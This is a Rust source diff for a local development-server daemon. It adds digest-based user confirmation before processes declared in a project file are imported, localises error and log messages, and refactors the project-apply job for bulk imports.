@@ -10,6 +10,7 @@ use std::collections::BTreeMap;
 use std::path::{Path, PathBuf};
 use std::sync::Arc;
 
+use sha2::{Digest, Sha256};
 use tokio::sync::watch;
 
 use yerd_config::{
@@ -17,7 +18,11 @@ use yerd_config::{
     PlannedStep, ProjectError, ProjectFile, ServiceAction, SiteSnapshot, SyncDelta,
     PROJECT_FILE_NAME,
 };
-use yerd_core::{Domain, PhpVersion, ProxyRule, ResponseHeader, Site, SiteKind, UpstreamTarget};
+use yerd_core::site_process::SiteProcess;
+use yerd_core::{
+    Domain, Language, PhpVersion, ProxyRule, ResponseHeader, Site, SiteKind, UpstreamTarget,
+};
+use yerd_i18n::tr;
 use yerd_ipc::{ErrorCode, JobState, Request, Response, ServiceRunState};
 use yerd_php::Downloader;
 use yerd_platform::node::InstalledNode;
@@ -33,6 +38,119 @@ pub const WARNING_PREFIX: &str = "warning:";
 /// Prefix of an apply-job log line that reports a failed item; any one fails
 /// the job.
 pub const FAILED_PREFIX: &str = "failed:";
+
+/// `sha256:<hex>` of the file's canonical `[[processes]]` block
+/// ([`ProjectFile::processes_toml`]), or `None` when it declares no processes.
+/// This is the value a user confirms and the site stores as its trust.
+#[must_use]
+pub fn processes_digest(file: &ProjectFile) -> Option<String> {
+    file.processes_toml()
+        .map(|text| format!("sha256:{}", hex::encode(Sha256::digest(text.as_bytes()))))
+}
+
+/// The digest of the `[[processes]]` block the site at `site` last confirmed.
+async fn stored_trust(state: &DaemonState, site: &Site) -> Option<String> {
+    let parked_key = site.document_root().to_string_lossy().into_owned();
+    let cfg = state.config.lock().await;
+    entry_for(
+        site.kind() == SiteKind::Linked,
+        site.name(),
+        &parked_key,
+        &cfg.site_processes.linked,
+        &cfg.site_processes.parked,
+    )
+    .and_then(|entry| entry.project_trust.clone())
+}
+
+/// The process definitions the site at `site` already runs.
+async fn current_processes(state: &DaemonState, site: &Site) -> Vec<SiteProcess> {
+    let parked_key = site.document_root().to_string_lossy().into_owned();
+    let cfg = state.config.lock().await;
+    entry_for(
+        site.kind() == SiteKind::Linked,
+        site.name(),
+        &parked_key,
+        &cfg.site_processes.linked,
+        &cfg.site_processes.parked,
+    )
+    .map(|entry| entry.set.processes().to_vec())
+    .unwrap_or_default()
+}
+
+/// What a site already accepts of a project file's `[[processes]]`: the
+/// digest it last confirmed and the definitions it already runs.
+#[derive(Debug, Default)]
+struct SiteTrust {
+    stored: Option<String>,
+    current: Vec<SiteProcess>,
+}
+
+impl SiteTrust {
+    async fn of(state: &DaemonState, site: Option<&Site>) -> Self {
+        match site {
+            Some(site) => Self {
+                stored: stored_trust(state, site).await,
+                current: current_processes(state, site).await,
+            },
+            None => Self::default(),
+        }
+    }
+
+    /// Whether `file`'s processes need no confirmation: the site confirmed
+    /// exactly this block, or every declared process already matches one the
+    /// site runs (added through the CLI or app, say), so applying changes
+    /// nothing.
+    fn trusts(&self, file: &ProjectFile, digest: Option<&str>) -> bool {
+        let Some(digest) = digest else {
+            return false;
+        };
+        self.stored.as_deref() == Some(digest)
+            || file.processes.iter().all(|p| self.current.contains(p))
+    }
+}
+
+/// A `ProjectConfig` reply for `file`, with its processes, their digest and
+/// whether `trust` (what the site already accepts) covers them.
+fn project_config_reply(
+    file_path: PathBuf,
+    exists: bool,
+    site: Option<String>,
+    file: &ProjectFile,
+    trust: &SiteTrust,
+) -> Response {
+    Response::ProjectConfig {
+        file: file_path,
+        exists,
+        site,
+        name: file.name.clone(),
+        contents: file.to_toml(),
+        project_processes: Box::new(project_processes(file, trust)),
+    }
+}
+
+fn project_processes(file: &ProjectFile, trust: &SiteTrust) -> yerd_ipc::ProjectProcesses {
+    let digest = processes_digest(file);
+    let processes_trusted = trust.trusts(file, digest.as_deref());
+    yerd_ipc::ProjectProcesses {
+        processes: file
+            .processes
+            .iter()
+            .map(crate::site_processes::spec_of)
+            .collect(),
+        processes_digest: digest,
+        processes_trusted,
+    }
+}
+
+/// `file`'s processes, their digest and whether the site at `site` already
+/// accepts them, as a `ProjectConfig` reply reports them.
+pub(crate) async fn processes_for(
+    state: &DaemonState,
+    site: Option<&Site>,
+    file: &ProjectFile,
+) -> yerd_ipc::ProjectProcesses {
+    project_processes(file, &SiteTrust::of(state, site).await)
+}
 
 /// A write-back change derived from one request. Domain requests carry the raw
 /// FQDN; [`sync`] converts it under the live TLD.
@@ -52,6 +170,7 @@ pub enum SyncChange {
 pub fn sync_target(req: &Request) -> Option<(String, SyncChange)> {
     let (site, change) = match req {
         Request::SetPhp { name, version } => (name, SyncChange::Delta(SyncDelta::Php(*version))),
+        Request::ClearPhp { name } => (name, SyncChange::Delta(SyncDelta::ClearPhp)),
         Request::SetSecure { name, secure } => {
             (name, SyncChange::Delta(SyncDelta::Secure(*secure)))
         }
@@ -164,7 +283,7 @@ fn write_delta(path: &Path, delta: SyncDelta) -> Result<bool, ProjectError> {
 /// Reply to `ProjectConfigDraft`: the directory's `.yerd.toml` if present,
 /// else a draft from the site at that directory, else defaults.
 pub async fn draft(path: &Path, state: &DaemonState) -> Response {
-    let dir = match resolve_dir(path).await {
+    let dir = match resolve_dir(path, state.lang()).await {
         Ok(dir) => dir,
         Err(resp) => return resp,
     };
@@ -182,13 +301,14 @@ pub async fn draft(path: &Path, state: &DaemonState) -> Response {
         ),
         (None, None) => (default_file(&dir, state).await, false),
     };
-    Response::ProjectConfig {
-        file: file_path,
+    let trust = SiteTrust::of(state, site.as_ref()).await;
+    project_config_reply(
+        file_path,
         exists,
-        site: site.map(|s| s.name().to_owned()),
-        name: file.name.clone(),
-        contents: file.to_toml(),
-    }
+        site.map(|s| s.name().to_owned()),
+        &file,
+        &trust,
+    )
 }
 
 /// Reply to `ExportProjectConfig`: write the site's current settings into its
@@ -204,16 +324,21 @@ pub async fn export(site: &str, state: &DaemonState) -> Response {
     let Some(found) = find_site_for_dir(state, &root).await else {
         return Response::Error {
             code: ErrorCode::NotFound,
-            message: format!("no site at {}", root.display()),
+            message: tr!(
+                state.lang(),
+                "daemon-project-no-site-at",
+                path = root.display().to_string()
+            ),
         };
     };
     if !found.name().eq_ignore_ascii_case(site) {
         return Response::Error {
             code: ErrorCode::InvalidPath,
-            message: format!(
-                "{} belongs to site {}; export that site instead",
-                root.display(),
-                found.name()
+            message: tr!(
+                state.lang(),
+                "daemon-project-belongs-to-site",
+                path = root.display().to_string(),
+                site = found.name()
             ),
         };
     }
@@ -223,7 +348,7 @@ pub async fn export(site: &str, state: &DaemonState) -> Response {
     let Some(found) = state.router.read().await.get(found.name()).cloned() else {
         return Response::Error {
             code: ErrorCode::NotFound,
-            message: format!("no site named '{site}'"),
+            message: tr!(state.lang(), "daemon-project-no-site-named", name = site),
         };
     };
     let current_root = found.document_root().to_path_buf();
@@ -235,10 +360,11 @@ pub async fn export(site: &str, state: &DaemonState) -> Response {
     if !still_here {
         return Response::Error {
             code: ErrorCode::InvalidPath,
-            message: format!(
-                "site {} no longer serves {}; export it again",
-                found.name(),
-                root.display()
+            message: tr!(
+                state.lang(),
+                "daemon-project-site-moved",
+                site = found.name(),
+                path = root.display().to_string()
             ),
         };
     }
@@ -256,23 +382,27 @@ pub async fn export(site: &str, state: &DaemonState) -> Response {
     if let Err(e) = save(&file_path, file.clone()).await {
         return project_error(&e);
     }
-    Response::ProjectConfig {
-        file: file_path,
-        exists: true,
-        site: Some(found.name().to_owned()),
-        name: file.name.clone(),
-        contents: file.to_toml(),
-    }
+    let trust = SiteTrust::of(state, Some(&found)).await;
+    project_config_reply(
+        file_path,
+        true,
+        Some(found.name().to_owned()),
+        &file,
+        &trust,
+    )
 }
 
 /// Reply to `ApplyProjectConfig`: validate synchronously (writing the wizard's
-/// `contents` first when given), then start the apply job.
+/// `contents` first when given), then start the apply job. The file's
+/// `[[processes]]` are imported only when `trust_processes` (the digest the
+/// user confirmed) or the site's stored trust matches the file being applied.
 pub async fn start_apply(
     path: PathBuf,
     contents: Option<String>,
+    trust_processes: Option<String>,
     state: Arc<DaemonState>,
 ) -> Response {
-    let prepared = match prepare(&path, contents, &state).await {
+    let prepared = match prepare(&path, contents, trust_processes, &state).await {
         Ok(prepared) => prepared,
         Err(resp) => return resp,
     };
@@ -282,19 +412,63 @@ pub async fn start_apply(
 
 /// A validated project file and the site name its apply reserves; the job
 /// applies exactly this, never a re-read of the file.
-struct Prepared {
+pub(crate) struct Prepared {
     dir: PathBuf,
     file: ProjectFile,
     name: String,
     owner: Option<String>,
+    trust: ProcessTrust,
 }
 
-async fn prepare(
+/// Whether an apply may import the file's `[[processes]]`, decided once in
+/// [`prepare`] from the digest of the exact file the job applies.
+#[derive(Debug, Clone, PartialEq, Eq)]
+enum ProcessTrust {
+    /// The file declares no processes.
+    NoProcesses,
+    /// The site already stores this digest.
+    Stored,
+    /// The user confirmed this digest for this apply; record it afterwards.
+    Confirmed(String),
+    /// Neither matches: skip the processes and warn.
+    Untrusted,
+}
+
+impl ProcessTrust {
+    fn decide(digest: Option<String>, stored: Option<&str>, confirmed: Option<&str>) -> Self {
+        match digest {
+            None => Self::NoProcesses,
+            Some(d) if stored == Some(d.as_str()) => Self::Stored,
+            Some(d) if confirmed == Some(d.as_str()) => Self::Confirmed(d),
+            Some(_) => Self::Untrusted,
+        }
+    }
+
+    fn allows_processes(&self) -> bool {
+        matches!(self, Self::Stored | Self::Confirmed(_))
+    }
+}
+
+pub(crate) async fn prepare(
     path: &Path,
     contents: Option<String>,
+    trust_processes: Option<String>,
     state: &DaemonState,
 ) -> Result<Prepared, Response> {
-    let dir = resolve_dir(path).await?;
+    prepare_named(path, contents, trust_processes, None, state).await
+}
+
+/// [`prepare`], with `fallback_name` used instead of the folder's slug when
+/// the file declares no `name` and no site serves the folder yet. The bulk
+/// import passes the other tool's name, which is what its plan shows.
+pub(crate) async fn prepare_named(
+    path: &Path,
+    contents: Option<String>,
+    trust_processes: Option<String>,
+    fallback_name: Option<String>,
+    state: &DaemonState,
+) -> Result<Prepared, Response> {
+    let dir = resolve_dir(path, state.lang()).await?;
     let file_path = dir.join(PROJECT_FILE_NAME);
     let tld = state.router.read().await.config().tld().to_owned();
     let file = match contents {
@@ -304,9 +478,10 @@ async fn prepare(
             let _guard = state.project_file_mutate.lock().await;
             let exists = || Response::Error {
                 code: ErrorCode::AlreadyExists,
-                message: format!(
-                    "{} already exists; run `yerd init` again to apply it",
-                    file_path.display()
+                message: tr!(
+                    state.lang(),
+                    "daemon-project-file-exists",
+                    path = file_path.display().to_string()
                 ),
             };
             let probe = file_path.clone();
@@ -324,29 +499,49 @@ async fn prepare(
             .map_err(|e| project_error(&e))?
             .ok_or_else(|| Response::Error {
                 code: ErrorCode::NotFound,
-                message: format!("no {PROJECT_FILE_NAME} in {}", dir.display()),
+                message: tr!(
+                    state.lang(),
+                    "daemon-project-no-file",
+                    file = PROJECT_FILE_NAME,
+                    path = dir.display().to_string()
+                ),
             })?,
     };
     file.validate_for_tld(&tld).map_err(|e| project_error(&e))?;
-    let owner = find_site_for_dir(state, &dir)
-        .await
-        .map(|site| site.name().to_owned());
+    let owner_site = find_site_for_dir(state, &dir).await;
+    let stored = match &owner_site {
+        Some(site) => stored_trust(state, site).await,
+        None => None,
+    };
+    let trust = ProcessTrust::decide(
+        processes_digest(&file),
+        stored.as_deref(),
+        trust_processes.as_deref(),
+    );
+    let owner = owner_site.map(|site| site.name().to_owned());
     let name = match (file.name.clone(), owner.clone()) {
         (Some(name), _) => name,
         (None, Some(site)) => site,
-        (None, None) => folder_slug(&dir).ok_or_else(|| Response::Error {
-            code: ErrorCode::InvalidPath,
-            message: format!(
-                "cannot derive a site name from {}; set `name` in {PROJECT_FILE_NAME}",
-                dir.display()
-            ),
-        })?,
+        (None, None) => {
+            fallback_name
+                .or_else(|| folder_slug(&dir))
+                .ok_or_else(|| Response::Error {
+                    code: ErrorCode::InvalidPath,
+                    message: tr!(
+                        state.lang(),
+                        "daemon-project-no-name",
+                        path = dir.display().to_string(),
+                        file = PROJECT_FILE_NAME
+                    ),
+                })?
+        }
     };
     Ok(Prepared {
         dir,
         file,
         name,
         owner,
+        trust,
     })
 }
 
@@ -363,9 +558,17 @@ async fn spawn_apply(
     Response::JobStarted { job_id }
 }
 
-enum Outcome {
-    Done { failed: usize },
+/// How one apply ended. The bulk import maps each site's outcome to log
+/// lines instead of finishing the job.
+pub(crate) enum Outcome {
+    /// Every step ran; `failed` items failed.
+    Done {
+        /// How many items failed.
+        failed: usize,
+    },
+    /// The job was cancelled.
     Cancelled,
+    /// The apply could not start or link the site.
     Fatal(String),
 }
 
@@ -376,44 +579,24 @@ async fn run_job(
     dl: Arc<dyn Downloader>,
     cancel_rx: watch::Receiver<bool>,
 ) {
-    let Prepared {
-        dir,
-        file,
-        name,
-        owner,
-    } = prepared;
-    let reserved: Vec<String> = std::iter::once(name.clone())
-        .chain(owner.filter(|o| *o != name))
-        .collect();
-    if !reserve_all(&state, &reserved).await {
-        state
-            .jobs
-            .finish(
-                &id,
-                JobState::Failed,
-                Some(format!(
-                    "a site named \"{name}\" is already being created or applied"
-                )),
-            )
-            .await;
-        return;
-    }
-    let outcome = run_apply(&id, &dir, &file, &name, &state, dl.as_ref(), &cancel_rx).await;
-    release_all(&state, &reserved).await;
+    let outcome = apply_in_job(&id, prepared, &state, dl.as_ref(), &cancel_rx, None).await;
     match outcome {
         Outcome::Done { failed: 0 } => {
             state.jobs.set_phase(&id, "Done").await;
             state.jobs.finish(&id, JobState::Succeeded, None).await;
         }
         Outcome::Done { failed } => {
-            let message = format!("{failed} item(s) could not be applied");
+            let message = tr!(state.lang(), "daemon-project-items-failed", count = failed);
             state
                 .jobs
                 .finish(&id, JobState::Failed, Some(message))
                 .await;
         }
         Outcome::Cancelled => {
-            state.jobs.push_log(&id, "cancelled".to_owned()).await;
+            state
+                .jobs
+                .push_log(&id, tr!(state.lang(), "daemon-project-cancelled"))
+                .await;
             state.jobs.finish(&id, JobState::Cancelled, None).await;
         }
         Outcome::Fatal(message) => {
@@ -426,19 +609,72 @@ async fn run_job(
     }
 }
 
+/// Applies one prepared file inside an existing job without finishing it.
+/// With `site_label`, every line names the site after its status prefix
+/// (`warning: acme: ...`), so the `warning:`/`failed:` prefixes stay first.
+/// A name another apply holds is [`Outcome::Fatal`].
+pub(crate) async fn apply_in_job(
+    id: &str,
+    prepared: Prepared,
+    state: &Arc<DaemonState>,
+    dl: &dyn Downloader,
+    cancel_rx: &watch::Receiver<bool>,
+    site_label: Option<&str>,
+) -> Outcome {
+    let Prepared {
+        dir,
+        file,
+        name,
+        owner,
+        trust,
+    } = prepared;
+    let reserved: Vec<String> = std::iter::once(name.clone())
+        .chain(owner.filter(|o| *o != name))
+        .collect();
+    if !reserve_all(state, &reserved).await {
+        return Outcome::Fatal(tr!(
+            state.lang(),
+            "daemon-project-name-busy",
+            name = name.as_str()
+        ));
+    }
+    let target = ApplyTarget {
+        dir: &dir,
+        file: &file,
+        name: &name,
+        trust: &trust,
+    };
+    let outcome = run_apply(id, target, state, dl, cancel_rx, site_label).await;
+    release_all(state, &reserved).await;
+    outcome
+}
+
 fn is_cancelled(cancel_rx: &watch::Receiver<bool>) -> bool {
     *cancel_rx.borrow()
 }
 
+/// What one apply job applies, borrowed from its [`Prepared`].
+struct ApplyTarget<'a> {
+    dir: &'a Path,
+    file: &'a ProjectFile,
+    name: &'a str,
+    trust: &'a ProcessTrust,
+}
+
 async fn run_apply(
     id: &str,
-    dir: &Path,
-    file: &ProjectFile,
-    name: &str,
+    target: ApplyTarget<'_>,
     state: &Arc<DaemonState>,
     dl: &dyn Downloader,
     cancel_rx: &watch::Receiver<bool>,
+    site_label: Option<&str>,
 ) -> Outcome {
+    let ApplyTarget {
+        dir,
+        file,
+        name,
+        trust,
+    } = target;
     if is_cancelled(cancel_rx) {
         return Outcome::Cancelled;
     }
@@ -447,6 +683,10 @@ async fn run_apply(
         state,
         dl,
         counts: Counts::default(),
+        processes_allowed: trust.allows_processes(),
+        processes_skipped: 0,
+        processes_failed: false,
+        label: site_label,
     };
     state.jobs.set_phase(id, "Linking").await;
     let site = match ap.resolve_site(file, dir, name).await {
@@ -465,6 +705,8 @@ async fn run_apply(
         }
         ap.step(&site_name, dir, &tld, step).await;
     }
+    ap.order_processes(&site_name, file).await;
+    ap.finish_processes(&site_name, trust).await;
     if is_cancelled(cancel_rx) {
         return Outcome::Cancelled;
     }
@@ -475,16 +717,15 @@ async fn run_apply(
         return Outcome::Cancelled;
     }
     let c = &ap.counts;
-    state
-        .jobs
-        .push_log(
-            id,
-            format!(
-                "done: {} applied, {} unchanged, {} warning(s), {} failed",
-                c.applied, c.unchanged, c.warnings, c.failed
-            ),
-        )
-        .await;
+    let summary = tr!(
+        state.lang(),
+        "daemon-project-done",
+        applied = c.applied,
+        unchanged = c.unchanged,
+        warnings = c.warnings,
+        failed = c.failed
+    );
+    ap.line(labelled(site_label, "", &summary)).await;
     Outcome::Done { failed: c.failed }
 }
 
@@ -496,49 +737,95 @@ struct Counts {
     failed: usize,
 }
 
+/// What [`Applier::available_labels`] found for one service.
+enum AvailableLabels {
+    Ready(Vec<String>),
+    Failed,
+    Cancelled,
+}
+
 struct Applier<'a> {
     id: &'a str,
     state: &'a Arc<DaemonState>,
     dl: &'a dyn Downloader,
     counts: Counts,
+    processes_allowed: bool,
+    processes_skipped: usize,
+    processes_failed: bool,
+    label: Option<&'a str>,
+}
+
+/// A job line: the status `prefix` (empty for progress) first, then the
+/// site label when the bulk import set one, then the text.
+pub(crate) fn labelled(label: Option<&str>, prefix: &str, text: &str) -> String {
+    let lead = if prefix.is_empty() {
+        String::new()
+    } else {
+        format!("{prefix} ")
+    };
+    match label {
+        Some(site) => format!("{lead}{site}: {text}"),
+        None => format!("{lead}{text}"),
+    }
 }
 
 impl Applier<'_> {
+    fn lang(&self) -> Language {
+        self.state.lang()
+    }
+
     async fn line(&self, line: String) {
         self.state.jobs.push_log(self.id, line).await;
     }
 
-    async fn applied(&mut self, verb: &str, what: impl std::fmt::Display) {
+    async fn applied(&mut self, verb: Verb, what: impl std::fmt::Display) {
         self.counts.applied += 1;
-        self.line(format!("{verb}: {what}")).await;
+        let lang = self.lang();
+        let verb = match verb {
+            Verb::Applied => tr!(lang, "daemon-project-verb-applied"),
+            Verb::Installed => tr!(lang, "daemon-project-verb-installed"),
+            Verb::Started => tr!(lang, "daemon-project-verb-started"),
+        };
+        self.line(labelled(self.label, "", &format!("{verb}: {what}")))
+            .await;
     }
 
     async fn unchanged(&mut self, what: impl std::fmt::Display) {
         self.counts.unchanged += 1;
-        self.line(format!("unchanged: {what}")).await;
+        let verb = tr!(self.lang(), "daemon-project-verb-unchanged");
+        self.line(labelled(self.label, "", &format!("{verb}: {what}")))
+            .await;
     }
 
     async fn warn(&mut self, what: impl std::fmt::Display) {
         self.counts.warnings += 1;
-        self.line(format!("{WARNING_PREFIX} {what}")).await;
+        self.line(labelled(self.label, WARNING_PREFIX, &what.to_string()))
+            .await;
     }
 
     async fn fail(&mut self, what: impl std::fmt::Display) {
         self.counts.failed += 1;
-        self.line(format!("{FAILED_PREFIX} {what}")).await;
+        self.line(labelled(self.label, FAILED_PREFIX, &what.to_string()))
+            .await;
     }
 
     async fn report(&mut self, label: String, resp: Response) -> bool {
         match resp {
             Response::Ok => {
-                self.applied("applied", label).await;
+                self.applied(Verb::Applied, label).await;
                 true
             }
             Response::Error {
                 code: ErrorCode::AlreadyExists,
                 message,
             } => {
-                self.warn(format!("{label}: {message}; skipped")).await;
+                self.warn(tr!(
+                    self.lang(),
+                    "daemon-project-skipped",
+                    label = label,
+                    message = message
+                ))
+                .await;
                 false
             }
             Response::Error { message, .. } => {
@@ -546,8 +833,7 @@ impl Applier<'_> {
                 false
             }
             other => {
-                self.fail(format!("{label}: unexpected reply {other:?}"))
-                    .await;
+                self.fail(unexpected(self.lang(), &label, &other)).await;
                 false
             }
         }
@@ -563,46 +849,81 @@ impl Applier<'_> {
         match find_site_for_dir(state, dir).await {
             None => {
                 link(state, name, dir).await?;
-                self.applied("applied", format!("linked {name}")).await;
+                self.applied(
+                    Verb::Applied,
+                    tr!(self.lang(), "daemon-project-linked", name = name),
+                )
+                .await;
             }
             Some(site) if site.kind() == SiteKind::Linked => {
                 match &file.name {
                     Some(declared) if declared != site.name() => {
-                        self.warn(format!(
-                            "this folder is linked as {}, so `name = \"{declared}\"` is not applied",
-                            site.name()
+                        self.warn(tr!(
+                            self.lang(),
+                            "daemon-project-linked-as",
+                            site = site.name(),
+                            declared = declared.as_str()
                         ))
                         .await;
                     }
-                    _ => self.unchanged(format!("site {}", site.name())).await,
+                    _ => {
+                        self.unchanged(tr!(self.lang(), "daemon-project-site", name = site.name()))
+                            .await;
+                    }
                 }
                 return Ok(site);
             }
             Some(parked) => match &file.name {
                 Some(declared) if declared != parked.name() => {
                     if let Err(message) = link(state, declared, dir).await {
-                        self.fail(format!("link as {declared}: {message}")).await;
+                        self.fail(tr!(
+                            self.lang(),
+                            "daemon-project-link-as-failed",
+                            name = declared.as_str(),
+                            message = message
+                        ))
+                        .await;
                         return Ok(parked);
                     }
-                    self.applied("applied", format!("linked {declared}")).await;
+                    self.applied(
+                        Verb::Applied,
+                        tr!(
+                            self.lang(),
+                            "daemon-project-linked",
+                            name = declared.as_str()
+                        ),
+                    )
+                    .await;
                     self.keep_parked_settings(file, declared, &parked).await;
                 }
                 _ => {
-                    self.unchanged(format!("site {}", parked.name())).await;
+                    self.unchanged(tr!(
+                        self.lang(),
+                        "daemon-project-site",
+                        name = parked.name()
+                    ))
+                    .await;
                     return Ok(parked);
                 }
             },
         }
-        find_site_for_dir(state, dir)
-            .await
-            .ok_or_else(|| format!("{} was linked but is not routed", dir.display()))
+        find_site_for_dir(state, dir).await.ok_or_else(|| {
+            tr!(
+                self.lang(),
+                "daemon-project-not-routed",
+                path = dir.display().to_string()
+            )
+        })
     }
 
     async fn keep_parked_settings(&mut self, file: &ProjectFile, name: &str, parked: &Site) {
         let Some(linked) = self.state.router.read().await.get(name).cloned() else {
             return;
         };
-        if file.php.is_none() && linked.php() != parked.php() {
+        if file.php.is_none()
+            && parked.php_pinned()
+            && (!linked.php_pinned() || linked.php() != parked.php())
+        {
             let resp = handle_mutation(
                 Request::SetPhp {
                     name: name.to_owned(),
@@ -612,7 +933,11 @@ impl Applier<'_> {
             )
             .await;
             self.report(
-                format!("PHP {} (kept from the parked site)", parked.php()),
+                tr!(
+                    self.lang(),
+                    "daemon-project-kept-from-parked",
+                    what = format!("PHP {}", parked.php())
+                ),
                 resp,
             )
             .await;
@@ -627,9 +952,10 @@ impl Applier<'_> {
             )
             .await;
             self.report(
-                format!(
-                    "{} (kept from the parked site)",
-                    https_label(parked.secure())
+                tr!(
+                    self.lang(),
+                    "daemon-project-kept-from-parked",
+                    what = https_label(self.lang(), parked.secure())
                 ),
                 resp,
             )
@@ -655,7 +981,11 @@ impl Applier<'_> {
             .await;
             let shown = if rel.is_empty() { "." } else { rel.as_str() };
             self.report(
-                format!("web root {shown} (kept from the parked site)"),
+                tr!(
+                    self.lang(),
+                    "daemon-project-kept-from-parked",
+                    what = tr!(self.lang(), "daemon-project-web-root", path = shown)
+                ),
                 resp,
             )
             .await;
@@ -668,7 +998,7 @@ impl Applier<'_> {
             PlannedAction::Link { .. } => {}
             PlannedAction::Php(version) => self.php(site, version, needed).await,
             PlannedAction::Secure(secure) => {
-                let label = https_label(secure).to_owned();
+                let label = https_label(self.lang(), secure);
                 let req = Request::SetSecure {
                     name: site.to_owned(),
                     secure,
@@ -681,7 +1011,8 @@ impl Applier<'_> {
                     name: site.to_owned(),
                     domain: fqdn.clone(),
                 };
-                self.mutation(format!("domain {fqdn}"), req, needed).await;
+                let label = tr!(self.lang(), "daemon-project-domain", domain = fqdn);
+                self.mutation(label, req, needed).await;
             }
             PlannedAction::Header(header) => {
                 let req = Request::SetResponseHeader {
@@ -689,11 +1020,16 @@ impl Applier<'_> {
                     name: header.name().to_owned(),
                     value: header.value().to_owned(),
                 };
-                self.mutation(format!("header {}", header.name()), req, needed)
-                    .await;
+                let label = tr!(self.lang(), "daemon-project-header", name = header.name());
+                self.mutation(label, req, needed).await;
             }
             PlannedAction::ProxyRule { rule, update } => {
-                let label = format!("proxy rule {} -> {}", rule.prefix(), rule.target());
+                let label = tr!(
+                    self.lang(),
+                    "daemon-project-proxy-rule",
+                    prefix = rule.prefix(),
+                    target = rule.target().to_string()
+                );
                 if !needed {
                     self.unchanged(label).await;
                     return;
@@ -712,6 +1048,111 @@ impl Applier<'_> {
                 self.report(label, resp).await;
             }
             PlannedAction::Node(selector) => self.node(site, dir, &selector, needed).await,
+            PlannedAction::Process { process, update } => {
+                self.process(site, &process, update, needed).await;
+            }
+            PlannedAction::IdleTimeout(minutes) => {
+                let req = Request::SetSiteProcessSettings {
+                    site: site.to_owned(),
+                    idle_timeout_minutes: Some(minutes),
+                    wake_on_shared: None,
+                    reset_idle_timeout: false,
+                    reset_wake_on_shared: false,
+                };
+                let label = tr!(
+                    self.lang(),
+                    "daemon-project-idle-timeout",
+                    minutes = minutes.to_string()
+                );
+                self.mutation(label, req, needed).await;
+            }
+        }
+    }
+
+    async fn process(&mut self, site: &str, process: &SiteProcess, update: bool, needed: bool) {
+        let label = tr!(self.lang(), "daemon-project-process", name = process.name());
+        if !needed {
+            self.unchanged(label).await;
+            return;
+        }
+        if !self.processes_allowed {
+            self.processes_skipped += 1;
+            return;
+        }
+        let spec = crate::site_processes::spec_of(process);
+        let req = if update {
+            Request::UpdateSiteProcess {
+                site: site.to_owned(),
+                name: process.name().to_owned(),
+                process: spec,
+            }
+        } else {
+            Request::AddSiteProcess {
+                site: site.to_owned(),
+                process: spec,
+            }
+        };
+        let resp = handle_mutation(req, self.state).await;
+        if !self.report(label, resp).await {
+            self.processes_failed = true;
+        }
+    }
+
+    /// Puts the site's processes in the file's declaration order once every
+    /// process step was applied, since `run` processes run in list order and
+    /// a newly added one would otherwise land after the existing ones. No
+    /// confirmation is needed for this: a declared process that is new or
+    /// changed and not confirmed is skipped (and counted), so when nothing was
+    /// skipped every declared definition is one the site already runs or one
+    /// the user approved, and only their order changes.
+    async fn order_processes(&mut self, site: &str, file: &ProjectFile) {
+        if file.processes.is_empty() || self.processes_skipped > 0 || self.processes_failed {
+            return;
+        }
+        let declared: Vec<&str> = file.processes.iter().map(SiteProcess::name).collect();
+        match crate::site_processes::order_like_project(self.state, site, &declared).await {
+            Ok(true) => {
+                let what = tr!(self.lang(), "daemon-project-process-order");
+                self.applied(Verb::Applied, what).await;
+            }
+            Ok(false) => {}
+            Err(message) => {
+                self.processes_failed = true;
+                let what = tr!(self.lang(), "daemon-project-process-order");
+                self.fail(format!("{what}: {message}")).await;
+            }
+        }
+    }
+
+    /// Warns once about processes skipped for want of trust, or records a
+    /// freshly confirmed digest once every process step succeeded.
+    async fn finish_processes(&mut self, site: &str, trust: &ProcessTrust) {
+        if self.processes_skipped > 0 {
+            let n = self.processes_skipped;
+            self.warn(tr!(
+                self.lang(),
+                "daemon-project-processes-unconfirmed",
+                count = n,
+                file = PROJECT_FILE_NAME
+            ))
+            .await;
+            return;
+        }
+        let ProcessTrust::Confirmed(digest) = trust else {
+            return;
+        };
+        if self.processes_failed {
+            return;
+        }
+        if let Err(message) =
+            crate::site_processes::record_project_trust(self.state, site, digest).await
+        {
+            self.fail(tr!(
+                self.lang(),
+                "daemon-project-process-trust-failed",
+                message = message
+            ))
+            .await;
         }
     }
 
@@ -728,9 +1169,11 @@ impl Applier<'_> {
         let label = format!("PHP {version}");
         if !crate::php_install::cli_binary_path(&self.state.dirs, version).is_file() {
             if version.is_legacy() {
-                self.fail(format!(
-                    "{label} is a legacy version and is not installed; run \
-                     `yerd install php {version} --legacy`, then `yerd init` again"
+                self.fail(tr!(
+                    self.lang(),
+                    "daemon-project-legacy-php",
+                    label = label.as_str(),
+                    version = version.to_string()
                 ))
                 .await;
                 return;
@@ -742,14 +1185,15 @@ impl Applier<'_> {
             let resp =
                 crate::ipc_server::install_php_with(version, false, self.state, self.dl).await;
             match resp {
-                Response::Ok => self.applied("installed", &label).await,
+                Response::Ok => self.applied(Verb::Installed, &label).await,
                 Response::Error { message, .. } => {
-                    self.fail(format!("install {label}: {message}")).await;
+                    self.fail(install_failed(self.lang(), &label, &message))
+                        .await;
                     return;
                 }
                 other => {
-                    self.fail(format!("install {label}: unexpected reply {other:?}"))
-                        .await;
+                    let what = install_label(self.lang(), &label);
+                    self.fail(unexpected(self.lang(), &what, &other)).await;
                     return;
                 }
             }
@@ -770,14 +1214,15 @@ impl Applier<'_> {
                     .set_phase(self.id, format!("Installing {label}"))
                     .await;
                 match crate::ipc_server::install_node_with(selector, self.state, self.dl).await {
-                    Response::Ok => self.applied("installed", &label).await,
+                    Response::Ok => self.applied(Verb::Installed, &label).await,
                     Response::Error { message, .. } => {
-                        self.fail(format!("install {label}: {message}")).await;
+                        self.fail(install_failed(self.lang(), &label, &message))
+                            .await;
                         return;
                     }
                     other => {
-                        self.fail(format!("install {label}: unexpected reply {other:?}"))
-                            .await;
+                        let what = install_label(self.lang(), &label);
+                        self.fail(unexpected(self.lang(), &what, &other)).await;
                         return;
                     }
                 }
@@ -789,10 +1234,12 @@ impl Applier<'_> {
         }
         if let Ok(Some(pinned)) = yerd_platform::node::project_file(dir, Some(dir)) {
             if !same_node_selector(&pinned.selector, selector) {
-                self.warn(format!(
-                    "{} pins Node {}, which wins over node = \"{selector}\"",
-                    pinned.kind.file_name(),
-                    pinned.selector
+                self.warn(tr!(
+                    self.lang(),
+                    "daemon-project-node-pinned",
+                    file = pinned.kind.file_name(),
+                    pinned = pinned.selector.as_str(),
+                    selector = selector
                 ))
                 .await;
             }
